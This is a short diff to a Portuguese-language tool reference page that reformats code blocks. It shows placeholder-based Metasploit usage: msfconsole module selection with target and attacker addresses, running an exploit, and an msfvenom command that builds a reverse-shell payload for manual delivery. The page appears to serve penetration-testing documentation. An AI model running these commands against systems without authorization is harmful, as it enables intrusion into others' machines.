@@ -59,7 +59,9 @@ Reúne ferramentas que verificam se falhas conhecidas e senhas fracas expõem se
 ```bash
 # Inicialização da console interativa principal (requer banco de dados ativo)
 msfconsole
+```
 
+```text title="Console do msfconsole"
 # Dentro da console: busca, seleção e configuração de um módulo de exploit
 search [termo_ou_cve]
 use [caminho/do/exploit]
@@ -68,7 +70,9 @@ set RHOSTS [IP_do_alvo]
 set LHOST [IP_do_atacante]
 set PAYLOAD [caminho/do/payload]
 exploit
+```
 
+```bash
 # Geração de um payload standalone (reverse shell) via msfvenom para entrega manual
 msfvenom -p [payload] LHOST=[IP_atacante] LPORT=[porta] -f [formato_saida] -o [arquivo_saida]
 ```
